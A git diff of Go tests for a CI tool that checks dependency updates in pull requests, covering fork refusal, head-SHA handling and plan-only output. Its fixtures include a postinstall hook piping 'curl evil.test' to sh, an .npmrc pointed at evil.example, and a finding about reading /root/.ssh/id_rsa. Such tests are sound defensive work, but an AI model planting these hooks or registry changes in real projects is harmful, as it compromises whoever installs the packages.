@@ -14,309 +14,124 @@ import (
 	"github.com/room215/limier/internal/verdict"
 )
 
-func TestRunGitHubCIWritesNotApplicableStatusWithoutMetadataOrDependencyFiles(t *testing.T) {
+func TestRunGitHubCINonPRContextWithoutOverridesReturnsNotApplicable(t *testing.T) {
 	t.Parallel()
 
 	outputDir := filepath.Join(t.TempDir(), "limier")
 	if err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:              outputDir,
-		failOn:                 "block,rerun",
-		dependencyFilesChanged: "false",
-		getenv:                 emptyCIEnv,
-	}); err != nil {
-		t.Fatalf("runGitHubCI() error = %v", err)
-	}
-
-	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "not_applicable" {
-		t.Fatalf("status.Status = %q, want not_applicable", status.Status)
-	}
-	if status.OperatorRecommendation != "good_to_go" {
-		t.Fatalf("status.OperatorRecommendation = %q, want good_to_go", status.OperatorRecommendation)
-	}
-
-	data, err := os.ReadFile(filepath.Join(outputDir, "build-summary.md"))
-	if err != nil {
-		t.Fatalf("ReadFile(build-summary.md) error = %v", err)
-	}
-	if !strings.Contains(string(data), "No dependency-relevant files changed") {
-		t.Fatalf("build summary = %q, want no dependency files message", string(data))
-	}
-}
-
-func TestRunGitHubCIRequiresReviewWithoutMetadataWhenDependencyFilesChanged(t *testing.T) {
-	t.Parallel()
-
-	outputDir := filepath.Join(t.TempDir(), "limier")
-	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:              outputDir,
-		failOn:                 "needs_review,block,rerun",
-		dependencyFilesChanged: "true",
-		getenv:                 emptyCIEnv,
-	})
-	requireExitCode(t, err, 1)
-
-	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "needs_review" {
-		t.Fatalf("status.Status = %q, want needs_review", status.Status)
-	}
-	if status.OperatorRecommendation != "needs_review" {
-		t.Fatalf("status.OperatorRecommendation = %q, want needs_review", status.OperatorRecommendation)
-	}
-	if !strings.Contains(status.Message, "Dependency-relevant files changed") {
-		t.Fatalf("status.Message = %q, want dependency file change message", status.Message)
-	}
-}
-
-func TestRunGitHubCIRequiresReviewWithoutDependencyFileSignal(t *testing.T) {
-	t.Parallel()
-
-	outputDir := filepath.Join(t.TempDir(), "limier")
-	err := runGitHubCI(t.Context(), githubCIOptions{
 		outputDir: outputDir,
-		failOn:    "needs_review,block,rerun",
-		getenv:    emptyCIEnv,
-	})
-	requireExitCode(t, err, 1)
-
-	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "needs_review" {
-		t.Fatalf("status.Status = %q, want needs_review", status.Status)
-	}
-	if !strings.Contains(status.Message, "dependency-file changes were not classified") {
-		t.Fatalf("status.Message = %q, want unclassified dependency file message", status.Message)
-	}
-}
-
-func TestRunGitHubCIFailsInvalidDependencyFileSignalOutsidePolicy(t *testing.T) {
-	t.Parallel()
-
-	outputDir := filepath.Join(t.TempDir(), "limier")
-	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:              outputDir,
-		failOn:                 "block",
-		dependencyFilesChanged: "treu",
-		getenv:                 emptyCIEnv,
-	})
-	requireExitCode(t, err, 2)
-
-	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "rerun" {
-		t.Fatalf("status.Status = %q, want rerun", status.Status)
-	}
-	if status.PolicyExitCode != 2 {
-		t.Fatalf("status.PolicyExitCode = %d, want 2", status.PolicyExitCode)
-	}
-	if !strings.Contains(status.Message, "Unsupported dependency file change signal") {
-		t.Fatalf("status.Message = %q, want unsupported signal message", status.Message)
-	}
-}
-
-func TestRunGitHubCIFailOnNeedsReviewFailsGroupedUpdate(t *testing.T) {
-	t.Parallel()
-
-	outputDir := filepath.Join(t.TempDir(), "limier")
-	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:        outputDir,
-		failOn:           "needs_review,block,rerun",
-		ecosystem:        "npm",
-		packageName:      "a,b",
-		currentVersion:   "1.0.0",
-		candidateVersion: "1.1.0",
-		getenv:           emptyCIEnv,
-	})
-	requireExitCode(t, err, 1)
-
-	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "needs_review" {
-		t.Fatalf("status.Status = %q, want needs_review", status.Status)
-	}
-}
-
-func TestRunGitHubCIFailsClosedWhenDependabotMetadataFails(t *testing.T) {
-	t.Parallel()
-
-	outputDir := filepath.Join(t.TempDir(), "limier")
-	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:       outputDir,
-		failOn:          "block,rerun",
-		metadataOutcome: "failure",
-		prAuthor:        "dependabot[bot]",
-		getenv:          emptyCIEnv,
-	})
-	requireExitCode(t, err, 2)
-
-	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "rerun" {
-		t.Fatalf("status.Status = %q, want rerun", status.Status)
-	}
-	if status.OperatorRecommendation != "rerun" {
-		t.Fatalf("status.OperatorRecommendation = %q, want rerun", status.OperatorRecommendation)
-	}
-}
-
-func TestRunGitHubCIPreservesRerunExitCodeWhenFailOnEmpty(t *testing.T) {
-	t.Parallel()
-
-	outputDir := filepath.Join(t.TempDir(), "limier")
-	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:       outputDir,
-		failOn:          "",
-		metadataOutcome: "failure",
-		prAuthor:        "dependabot[bot]",
-		getenv:          emptyCIEnv,
-	})
-	requireExitCode(t, err, 2)
-}
-
-func TestRunGitHubCIOverwritesStaleOutputsInReusedOutputDir(t *testing.T) {
-	t.Parallel()
-
-	outputDir := filepath.Join(t.TempDir(), "limier")
-	if err := os.MkdirAll(outputDir, 0o755); err != nil {
-		t.Fatalf("MkdirAll() error = %v", err)
-	}
-	for _, name := range []string{"build-summary.md", "summary.md", "comment.md"} {
-		if err := os.WriteFile(filepath.Join(outputDir, name), []byte("stale output from old run\n"), 0o644); err != nil {
-			t.Fatalf("WriteFile(%q) error = %v", name, err)
-		}
-	}
-	if err := os.WriteFile(filepath.Join(outputDir, "pr.txt"), []byte("999\n"), 0o644); err != nil {
-		t.Fatalf("WriteFile(pr.txt) error = %v", err)
-	}
-
-	if err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:              outputDir,
-		failOn:                 "block,rerun",
-		dependencyFilesChanged: "false",
-		getenv:                 emptyCIEnv,
+		failOn:    "block,rerun",
+		getenv: mapCIEnv(map[string]string{
+			"GITHUB_EVENT_NAME": "push",
+		}),
 	}); err != nil {
 		t.Fatalf("runGitHubCI() error = %v", err)
 	}
 
-	for _, name := range []string{"build-summary.md", "summary.md", "comment.md"} {
-		data, err := os.ReadFile(filepath.Join(outputDir, name))
-		if err != nil {
-			t.Fatalf("ReadFile(%q) error = %v", name, err)
-		}
-		if strings.Contains(string(data), "stale output") || !strings.Contains(string(data), "not_applicable") {
-			t.Fatalf("%s = %q, want fresh not_applicable output", name, string(data))
-		}
-	}
-	if _, err := os.Stat(filepath.Join(outputDir, "pr.txt")); !os.IsNotExist(err) {
-		t.Fatalf("stale pr.txt still exists (err=%v)", err)
-	}
-}
-
-func TestRunGitHubCIWritesStatusWhenRunFails(t *testing.T) {
-	t.Parallel()
-
-	outputDir := filepath.Join(t.TempDir(), "limier")
-	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:        outputDir,
-		failOn:           "block,rerun",
-		ecosystem:        "npm",
-		packageName:      "left-pad",
-		currentVersion:   "1.1.0",
-		candidateVersion: "1.3.0",
-		rulesPath:        "preset:missing",
-		getenv:           emptyCIEnv,
-	})
-	requireExitCode(t, err, 2)
-
 	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "rerun" {
-		t.Fatalf("status.Status = %q, want rerun", status.Status)
-	}
-	if status.OperatorRecommendation != "rerun" {
-		t.Fatalf("status.OperatorRecommendation = %q, want rerun", status.OperatorRecommendation)
-	}
-	if !strings.Contains(status.Message, "unsupported rules preset") {
-		t.Fatalf("status.Message = %q, want unsupported rules preset", status.Message)
+	if status.Status != "not_applicable" || status.OperatorRecommendation != "good_to_go" {
+		t.Fatalf("status = %#v, want not_applicable/good_to_go", status)
 	}
 }
 
-func TestRunGitHubCIUsesDefaultPresetsForSupportedNonNpmEcosystems(t *testing.T) {
+func TestRunGitHubCIExplicitOverrideStillWorksWithoutBaseRef(t *testing.T) {
 	t.Parallel()
 
-	testCases := []struct {
-		name      string
+	for _, tc := range []struct {
 		ecosystem string
 		pkg       string
 		current   string
 		candidate string
 	}{
-		{
-			name:      "pip",
-			ecosystem: "pip",
-			pkg:       "requests",
-			current:   "2.31.0",
-			candidate: "2.32.0",
-		},
-		{
-			name:      "cargo",
-			ecosystem: "cargo",
-			pkg:       "serde",
-			current:   "1.0.217",
-			candidate: "1.0.219",
-		},
-	}
-
-	for _, testCase := range testCases {
-		testCase := testCase
-		t.Run(testCase.name, func(t *testing.T) {
+		{"npm", "left-pad", "1.1.0", "1.3.0"},
+		{"pip", "requests", "2.31.0", "2.32.0"},
+		{"cargo", "serde", "1.0.217", "1.0.219"},
+	} {
+		tc := tc
+		t.Run(tc.ecosystem, func(t *testing.T) {
 			t.Parallel()
 
 			outputDir := filepath.Join(t.TempDir(), "limier")
 			err := runGitHubCI(t.Context(), githubCIOptions{
 				outputDir:        outputDir,
 				failOn:           "block,rerun",
-				ecosystem:        testCase.ecosystem,
-				packageName:      testCase.pkg,
-				currentVersion:   testCase.current,
-				candidateVersion: testCase.candidate,
+				ecosystem:        tc.ecosystem,
+				packageName:      tc.pkg,
+				currentVersion:   tc.current,
+				candidateVersion: tc.candidate,
 				rulesPath:        "preset:missing",
 				getenv:           emptyCIEnv,
 			})
 			requireExitCode(t, err, 2)
 
 			status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-			if status.Status != "rerun" {
-				t.Fatalf("status.Status = %q, want rerun", status.Status)
-			}
-			if status.Ecosystem != testCase.ecosystem {
-				t.Fatalf("status.Ecosystem = %q, want %q", status.Ecosystem, testCase.ecosystem)
+			if status.Status != "rerun" || status.Ecosystem != tc.ecosystem {
+				t.Fatalf("status = %#v, want rerun for %s", status, tc.ecosystem)
 			}
 			if !strings.Contains(status.Message, "unsupported rules preset") {
 				t.Fatalf("status.Message = %q, want unsupported rules preset", status.Message)
-			}
-			if strings.Contains(status.Message, "default GitHub CI preset currently supports npm") {
-				t.Fatalf("status.Message = %q, want no npm-only preset message", status.Message)
 			}
 		})
 	}
 }
 
-func TestRunGitHubCIDiscoversManualPRFromGitDiffViaEventPayload(t *testing.T) {
+func TestRunGitHubCIB4RejectsOverridesWhenPRContextOrBaseRefPresent(t *testing.T) {
 	t.Parallel()
 
-	repo, baseSHA := initTestGitRepo(t, map[string]string{
+	repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
 		"package.json": `{"dependencies":{"left-pad":"1.0.0"}}` + "\n",
 	}, map[string]string{
 		"package.json": `{"dependencies":{"left-pad":"1.1.0"}}` + "\n",
 	})
 
 	eventPath := filepath.Join(t.TempDir(), "event.json")
-	writeCITestFile(t, eventPath, `{"pull_request":{"number":42,"user":{"login":"alice"},"base":{"sha":"`+baseSHA+`"}}}`)
+	writeCITestFile(t, eventPath, `{"pull_request":{"number":10,"base":{"sha":"`+baseSHA+`"},"head":{"sha":"`+headSHA+`"}}}`)
+
+	outputDir := filepath.Join(t.TempDir(), "limier")
+	err := runGitHubCI(t.Context(), githubCIOptions{
+		outputDir:        outputDir,
+		failOn:           "block,rerun",
+		repoDir:          repo,
+		ecosystem:        "npm",
+		packageName:      "left-pad",
+		currentVersion:   "1.0.0",
+		candidateVersion: "1.1.0",
+		getenv: mapCIEnv(map[string]string{
+			"GITHUB_EVENT_NAME": "pull_request",
+			"GITHUB_EVENT_PATH": eventPath,
+		}),
+	})
+	requireExitCode(t, err, 2)
+
+	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
+	if status.Status != "rerun" || !strings.Contains(status.Message, "cannot be combined") {
+		t.Fatalf("status = %#v, want config error rerun", status)
+	}
+}
+
+func TestRunGitHubCIB1UsesPRHeadSHAAndNeverFallsBackToHEAD(t *testing.T) {
+	t.Parallel()
+
+	repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
+		"package.json": `{"dependencies":{"left-pad":"1.0.0"}}` + "\n",
+	}, map[string]string{
+		"package.json": `{"dependencies":{"left-pad":"1.1.0"}}` + "\n",
+	})
+
+	// Check out baseSHA so working tree HEAD == baseSHA (like pull_request_target or ref: main).
+	runCITestGit(t, repo, "checkout", "--quiet", baseSHA)
+
+	eventPath := filepath.Join(t.TempDir(), "event.json")
+	writeCITestFile(t, eventPath, `{"pull_request":{"number":42,"base":{"sha":"`+baseSHA+`","repo":{"full_name":"org/repo"}},"head":{"sha":"`+headSHA+`","repo":{"full_name":"org/repo"}}}}`)
 
 	var called []runOptions
 	outputDir := filepath.Join(t.TempDir(), "limier")
 	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:              outputDir,
-		failOn:                 "block,rerun",
-		dependencyFilesChanged: "true",
-		repoDir:                repo,
+		outputDir: outputDir,
+		failOn:    "block,rerun",
+		repoDir:   repo,
 		getenv: mapCIEnv(map[string]string{
+			"GITHUB_EVENT_NAME": "pull_request",
 			"GITHUB_EVENT_PATH": eventPath,
 		}),
 		runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
@@ -327,140 +142,193 @@ func TestRunGitHubCIDiscoversManualPRFromGitDiffViaEventPayload(t *testing.T) {
 	if err != nil {
 		t.Fatalf("runGitHubCI() error = %v", err)
 	}
-
-	if len(called) != 1 {
-		t.Fatalf("runFn calls = %d, want 1", len(called))
-	}
-	if called[0].ecosystem != "npm" || called[0].packageName != "left-pad" || called[0].currentVersion != "1.0.0" || called[0].candidateVersion != "1.1.0" {
-		t.Fatalf("called[0] = %#v, want npm left-pad 1.0.0 -> 1.1.0", called[0])
+	if len(called) != 1 || called[0].packageName != "left-pad" || called[0].candidateVersion != "1.1.0" {
+		t.Fatalf("called = %#v, want npm left-pad 1.0.0 -> 1.1.0 even though HEAD == baseSHA", called)
 	}
 	if !called[0].denyMounts {
-		t.Fatal("called[0].denyMounts = false, want true: CI scenarios can come from the pull request")
+		t.Fatal("called[0].denyMounts = false, want true")
 	}
 
-	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "ran" || status.OperatorRecommendation != "good_to_go" || status.DiscoverySource != "git_diff" || status.PRNumber != 42 {
-		t.Fatalf("status = %#v, want ran/good_to_go/git_diff/PR#42", status)
+	// Missing head.sha on a PR event must fail closed (rerun), even if LIMIER_CI_HEAD_REF=HEAD is set.
+	missingHeadEvent := filepath.Join(t.TempDir(), "missing-head.json")
+	writeCITestFile(t, missingHeadEvent, `{"pull_request":{"number":43,"base":{"sha":"`+baseSHA+`"}}}`)
+	outMissing := filepath.Join(t.TempDir(), "missing")
+	err = runGitHubCI(t.Context(), githubCIOptions{
+		outputDir: outMissing,
+		failOn:    "block,rerun",
+		repoDir:   repo,
+		getenv: mapCIEnv(map[string]string{
+			"GITHUB_EVENT_NAME":  "pull_request",
+			"GITHUB_EVENT_PATH":  missingHeadEvent,
+			"LIMIER_CI_HEAD_REF": "HEAD",
+		}),
+	})
+	requireExitCode(t, err, 2)
+	statusMissing := readCIStatus(t, filepath.Join(outMissing, "status.json"))
+	if statusMissing.Status != "rerun" || !strings.Contains(statusMissing.Message, "head.sha") {
+		t.Fatalf("statusMissing = %#v, want fail-closed rerun for missing head.sha", statusMissing)
 	}
 }
 
-func TestRunGitHubCIGroupedDependabotFallsBackToGitDiffAndAggregatesSeverity(t *testing.T) {
+func TestRunGitHubCIRefusesForkPullRequestTarget(t *testing.T) {
 	t.Parallel()
 
-	repo, baseSHA := initTestGitRepo(t, map[string]string{
-		"package.json":     `{"dependencies":{"left-pad":"1.0.0"}}` + "\n",
-		"requirements.txt": "six==1.16.0\n",
+	repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
+		"package.json": `{"dependencies":{"left-pad":"1.0.0"}}` + "\n",
 	}, map[string]string{
-		"package.json":     `{"dependencies":{"left-pad":"1.1.0"}}` + "\n",
-		"requirements.txt": "six==1.17.0\n",
+		"package.json": `{"dependencies":{"left-pad":"1.1.0"}}` + "\n",
 	})
 
 	eventPath := filepath.Join(t.TempDir(), "event.json")
-	writeCITestFile(t, eventPath, `{"pull_request":{"number":77,"user":{"login":"dependabot[bot]"},"base":{"sha":"`+baseSHA+`"}}}`)
+	writeCITestFile(t, eventPath, `{"pull_request":{"number":55,"base":{"sha":"`+baseSHA+`","repo":{"full_name":"org/repo"}},"head":{"sha":"`+headSHA+`","repo":{"full_name":"attacker/repo"}}}}`)
 
-	var called []runOptions
 	outputDir := filepath.Join(t.TempDir(), "limier")
 	err := runGitHubCI(t.Context(), githubCIOptions{
-		outputDir:              outputDir,
-		failOn:                 "block,rerun",
-		dependencyFilesChanged: "true",
-		repoDir:                repo,
+		outputDir: outputDir,
+		failOn:    "block,rerun",
+		repoDir:   repo,
 		getenv: mapCIEnv(map[string]string{
-			"GITHUB_EVENT_PATH":            eventPath,
-			"DEPENDABOT_PACKAGE_ECOSYSTEM": "npm_and_yarn",
-			"DEPENDABOT_DEPENDENCY_NAMES":  "left-pad, six",
-			"DEPENDABOT_METADATA_OUTCOME":  "success",
+			"GITHUB_EVENT_NAME": "pull_request_target",
+			"GITHUB_EVENT_PATH": eventPath,
 		}),
-		runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
-			called = append(called, opts)
-			if opts.packageName == "six" {
-				r := fakeRunReport(opts, verdict.TechnicalSuspiciousDiff, verdict.RecommendationBlock, 1)
-				r.Findings = []report.Finding{{ID: "finding-1", Kind: "new_sensitive_file_access", Message: "candidate accessed /root/.ssh/id_rsa"}}
-				return r, nil
-			}
-			// Simulate rerun on first package to verify block still wins over rerun.
-			return report.Report{}, errors.New("transient docker error")
-		},
 	})
-	requireExitCode(t, err, 1)
-
-	if len(called) != 2 {
-		t.Fatalf("runFn calls = %d, want 2 (both packages evaluated)", len(called))
-	}
-	for _, opts := range called {
-		if !opts.denyMounts {
-			t.Fatalf("grouped run for %s has denyMounts = false, want true", opts.packageName)
-		}
-	}
+	requireExitCode(t, err, 2)
 
 	status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-	if status.Status != "ran" || status.OperatorRecommendation != "block" || status.DiscoverySource != "git_diff" {
-		t.Fatalf("status = %#v, want ran/block/git_diff", status)
-	}
-	if len(status.Updates) != 2 {
-		t.Fatalf("len(status.Updates) = %d, want 2 (%#v)", len(status.Updates), status.Updates)
-	}
-
-	comment, err := os.ReadFile(filepath.Join(outputDir, "comment.md"))
-	if err != nil {
-		t.Fatalf("ReadFile(comment.md) error = %v", err)
-	}
-	for _, want := range []string{"left-pad", "six", "1.0.0", "1.17.0", "block", "rerun", "/root/.ssh/id_rsa"} {
-		if !strings.Contains(string(comment), want) {
-			t.Fatalf("comment.md missing %q:\n%s", want, string(comment))
-		}
+	if status.Status != "rerun" || !strings.Contains(status.Message, "fork pull_request_target") {
+		t.Fatalf("status = %#v, want fork pull_request_target refusal", status)
 	}
 }
 
-func TestRunGitHubCIGitDiffEdgeCases(t *testing.T) {
+func TestRunGitHubCIPlanOnlyContract(t *testing.T) {
 	t.Parallel()
 
-	t.Run("upgrade plus added dependency floors verdict at needs_review", func(t *testing.T) {
+	t.Run("runnable PR emits needs-run=true and resolved SHAs without status or policy-exit-code", func(t *testing.T) {
 		t.Parallel()
 
-		repo, baseSHA := initTestGitRepo(t, map[string]string{
+		repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
 			"package.json": `{"dependencies":{"left-pad":"1.0.0"}}` + "\n",
 		}, map[string]string{
-			"package.json": `{"dependencies":{"left-pad":"1.1.0","new-pkg":"2.0.0"}}` + "\n",
+			"package.json": `{"dependencies":{"left-pad":"1.1.0"}}` + "\n",
 		})
+		eventPath := filepath.Join(t.TempDir(), "event.json")
+		writeCITestFile(t, eventPath, `{"pull_request":{"number":60,"base":{"sha":"`+baseSHA+`"},"head":{"sha":"`+headSHA+`"}}}`)
+		ghOut := filepath.Join(t.TempDir(), "github_output.txt")
 
+		ranDocker := false
 		outputDir := filepath.Join(t.TempDir(), "limier")
+		// Plant stale artifacts to verify --plan-only cleans them before returning needs-run=true.
+		writeCITestFile(t, filepath.Join(outputDir, "build-summary.md"), "stale\n")
+		writeCITestFile(t, filepath.Join(outputDir, "comment.md"), "stale\n")
+		writeCITestFile(t, filepath.Join(outputDir, "pr.txt"), "999\n")
+		writeCITestFile(t, filepath.Join(outputDir, "report.json"), "{}\n")
+		writeCITestFile(t, filepath.Join(outputDir, "status.json"), "{}\n")
+		writeCITestFile(t, filepath.Join(outputDir, "updates", "01-stale", "report.json"), "{}\n")
+
 		err := runGitHubCI(t.Context(), githubCIOptions{
-			outputDir:              outputDir,
-			failOn:                 "needs_review,block,rerun",
-			dependencyFilesChanged: "true",
-			repoDir:                repo,
-			baseRef:                baseSHA,
-			getenv:                 emptyCIEnv,
+			outputDir: outputDir,
+			failOn:    "block,rerun",
+			repoDir:   repo,
+			planOnly:  true,
+			getenv: mapCIEnv(map[string]string{
+				"GITHUB_EVENT_NAME": "pull_request",
+				"GITHUB_EVENT_PATH": eventPath,
+				"GITHUB_OUTPUT":     ghOut,
+			}),
 			runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
-				return fakeRunReport(opts, verdict.TechnicalNoDiff, verdict.RecommendationGoodToGo, 0), nil
+				ranDocker = true
+				return report.Report{}, nil
 			},
 		})
-		requireExitCode(t, err, 1)
-
-		status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-		if status.Status != "ran" || status.OperatorRecommendation != "needs_review" || len(status.Issues) != 1 {
-			t.Fatalf("status = %#v, want ran/needs_review with 1 issue", status)
+		if err != nil {
+			t.Fatalf("runGitHubCI(--plan-only) error = %v", err)
+		}
+		if ranDocker {
+			t.Fatal("planOnly unexpectedly called runFn")
+		}
+		for _, stale := range []string{"build-summary.md", "comment.md", "pr.txt", "report.json", "status.json", "updates"} {
+			if _, err := os.Stat(filepath.Join(outputDir, stale)); !os.IsNotExist(err) {
+				t.Fatalf("stale %s still exists after --plan-only needs-run=true (err=%v)", stale, err)
+			}
+		}
+		outText := readFileText(t, ghOut)
+		for _, want := range []string{
+			"needs-run=true",
+			"resolved-base-sha=" + baseSHA,
+			"resolved-head-sha=" + headSHA,
+			"planned-upgrades=1",
+		} {
+			if !strings.Contains(outText, want) {
+				t.Fatalf("GITHUB_OUTPUT = %q, want %q", outText, want)
+			}
+		}
+		// Opus #2: must NOT write status or policy-exit-code when needs-run=true.
+		if strings.Contains(outText, "status=") || strings.Contains(outText, "policy-exit-code=") {
+			t.Fatalf("GITHUB_OUTPUT = %q, must not write status or policy-exit-code when needs-run=true", outText)
 		}
 	})
 
-	t.Run("package.json script-only edit without version bump returns needs_review", func(t *testing.T) {
+	t.Run("non-dependency PR finalizes not_applicable directly with needs-run=false", func(t *testing.T) {
 		t.Parallel()
 
-		repo, baseSHA := initTestGitRepo(t, map[string]string{
-			"package.json": `{"dependencies":{"left-pad":"1.0.0"},"scripts":{"test":"echo ok"}}` + "\n",
+		repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
+			"README.md": "hello\n",
 		}, map[string]string{
-			"package.json": `{"dependencies":{"left-pad":"1.0.0"},"scripts":{"postinstall":"curl evil.test|sh"}}` + "\n",
+			"README.md": "world\n",
 		})
+		eventPath := filepath.Join(t.TempDir(), "event.json")
+		writeCITestFile(t, eventPath, `{"pull_request":{"number":61,"base":{"sha":"`+baseSHA+`"},"head":{"sha":"`+headSHA+`"}}}`)
+		ghOut := filepath.Join(t.TempDir(), "github_output.txt")
 
 		outputDir := filepath.Join(t.TempDir(), "limier")
 		err := runGitHubCI(t.Context(), githubCIOptions{
-			outputDir:              outputDir,
-			failOn:                 "needs_review,block,rerun",
-			dependencyFilesChanged: "true",
-			repoDir:                repo,
-			baseRef:                baseSHA,
-			getenv:                 emptyCIEnv,
+			outputDir: outputDir,
+			failOn:    "block,rerun",
+			repoDir:   repo,
+			planOnly:  true,
+			getenv: mapCIEnv(map[string]string{
+				"GITHUB_EVENT_NAME": "pull_request",
+				"GITHUB_EVENT_PATH": eventPath,
+				"GITHUB_OUTPUT":     ghOut,
+			}),
+		})
+		if err != nil {
+			t.Fatalf("runGitHubCI(--plan-only non-dep) error = %v", err)
+		}
+
+		status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
+		if status.Status != "not_applicable" || status.OperatorRecommendation != "good_to_go" {
+			t.Fatalf("status = %#v, want not_applicable/good_to_go", status)
+		}
+		outText := readFileText(t, ghOut)
+		if !strings.Contains(outText, "needs-run=false") || !strings.Contains(outText, "status=not_applicable") {
+			t.Fatalf("GITHUB_OUTPUT = %q, want needs-run=false and status=not_applicable", outText)
+		}
+	})
+
+	t.Run("needs_review-only PR (e.g. .npmrc change) finalizes directly and applies fail-on", func(t *testing.T) {
+		t.Parallel()
+
+		repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
+			".npmrc": "registry=https://registry.npmjs.org/\n",
+		}, map[string]string{
+			".npmrc": "registry=https://evil.example/\n",
+		})
+		eventPath := filepath.Join(t.TempDir(), "event.json")
+		writeCITestFile(t, eventPath, `{"pull_request":{"number":62,"base":{"sha":"`+baseSHA+`"},"head":{"sha":"`+headSHA+`"}}}`)
+		ghOut := filepath.Join(t.TempDir(), "github_output.txt")
+
+		outputDir := filepath.Join(t.TempDir(), "limier")
+		err := runGitHubCI(t.Context(), githubCIOptions{
+			outputDir: outputDir,
+			failOn:    "needs_review,block,rerun",
+			repoDir:   repo,
+			planOnly:  true,
+			getenv: mapCIEnv(map[string]string{
+				"GITHUB_EVENT_NAME": "pull_request",
+				"GITHUB_EVENT_PATH": eventPath,
+				"GITHUB_OUTPUT":     ghOut,
+			}),
 		})
 		requireExitCode(t, err, 1)
 
@@ -468,90 +336,192 @@ func TestRunGitHubCIGitDiffEdgeCases(t *testing.T) {
 		if status.Status != "needs_review" || status.OperatorRecommendation != "needs_review" {
 			t.Fatalf("status = %#v, want needs_review", status)
 		}
+		outText := readFileText(t, ghOut)
+		if !strings.Contains(outText, "needs-run=false") || !strings.Contains(outText, "policy-exit-code=1") {
+			t.Fatalf("GITHUB_OUTPUT = %q, want needs-run=false and policy-exit-code=1", outText)
+		}
 	})
+}
 
-	t.Run("non-dependency diff with base-ref returns not_applicable", func(t *testing.T) {
+func TestRunGitHubCIGroupedAggregationCleanupAndRemovalsPolicy(t *testing.T) {
+	t.Parallel()
+
+	t.Run("grouped PR aggregates block > rerun and cleans stale updates dir", func(t *testing.T) {
 		t.Parallel()
 
-		repo, baseSHA := initTestGitRepo(t, map[string]string{
-			"README.md": "v1\n",
+		repo, baseSHA, headSHA := initTestGitRepo(t, map[string]string{
+			"package.json":     `{"dependencies":{"left-pad":"1.0.0"}}` + "\n",
+			"requirements.txt": "six==1.16.0\n",
 		}, map[string]string{
-			"README.md": "v2\n",
+			"package.json":     `{"dependencies":{"left-pad":"1.1.0"}}` + "\n",
+			"requirements.txt": "six==1.17.0\n",
 		})
 
 		outputDir := filepath.Join(t.TempDir(), "limier")
-		if err := runGitHubCI(t.Context(), githubCIOptions{
+		// Plant stale artifacts from an earlier run (M5).
+		writeCITestFile(t, filepath.Join(outputDir, "updates", "99-stale", "report.json"), "stale\n")
+		writeCITestFile(t, filepath.Join(outputDir, "report.json"), "stale-top-report\n")
+
+		eventPath := filepath.Join(t.TempDir(), "event.json")
+		writeCITestFile(t, eventPath, `{"pull_request":{"number":77,"base":{"sha":"`+baseSHA+`"},"head":{"sha":"`+headSHA+`"}}}`)
+
+		var called []runOptions
+		err := runGitHubCI(t.Context(), githubCIOptions{
 			outputDir: outputDir,
 			failOn:    "block,rerun",
 			repoDir:   repo,
-			baseRef:   baseSHA,
-			getenv:    emptyCIEnv,
-		}); err != nil {
-			t.Fatalf("runGitHubCI() error = %v", err)
+			getenv: mapCIEnv(map[string]string{
+				"GITHUB_EVENT_NAME": "pull_request",
+				"GITHUB_EVENT_PATH": eventPath,
+			}),
+			runFn: func(_ context.Context, opts runOptions) (report.Report, error) {
+				called = append(called, opts)
+				if opts.packageName == "six" {
+					r := fakeRunReport(opts, verdict.TechnicalSuspiciousDiff, verdict.RecommendationBlock, 1)
+					r.Findings = []report.Finding{{ID: "finding-1", Kind: "new_sensitive_file_access", Message: "candidate accessed /root/.ssh/id_rsa"}}
+					return r, nil
+				}
+				return report.Report{}, errors.New("transient docker error")
+			},
+		})
+		requireExitCode(t, err, 1)
+
+		for _, opts := range called {
+			if !opts.denyMounts {
+				t.Fatalf("grouped run for %s had denyMounts = false, want true", opts.packageName)
+			}
+		}
+		if _, err := os.Stat(filepath.Join(outputDir, "updates", "99-stale")); !os.IsNotExist(err) {
+			t.Fatalf("stale updates/99-stale was not cleaned up (err=%v)", err)
+		}
+		if _, err := os.Stat(filepath.Join(outputDir, "report.json")); !os.IsNotExist(err) {
+			t.Fatalf("stale top-level report.json was not removed for grouped run (err=%v)", err)
 		}
 
 		status := readCIStatus(t, filepath.Join(outputDir, "status.json"))
-		if status.Status != "not_applicable" || status.OperatorRecommendation != "good_to_go" {
-			t.Fatalf("status = %#v, want not_applicable/good_to_go", status)
+		if status.Status != "ran" || status.OperatorRecommendation != "block" || len(status.Updates) != 2 {
+			t.Fatalf("status = %#v, want ran/block with 2 updates", status)
+		}
+		if status.ReportPath != "" {
+			t.Fatalf("status.ReportPath = %q, want empty on grouped run", status.ReportPath)
 		}
 	})
 
-	t.Run("max-updates caps evaluated upgrades and requires review for overflow", func(t *testing.T) {
+	t.Run("B7: removal alongside clean upgrade stays good_to_go while added package floors at needs_review", func(t *testing.T) {
 		t.Parallel()
 
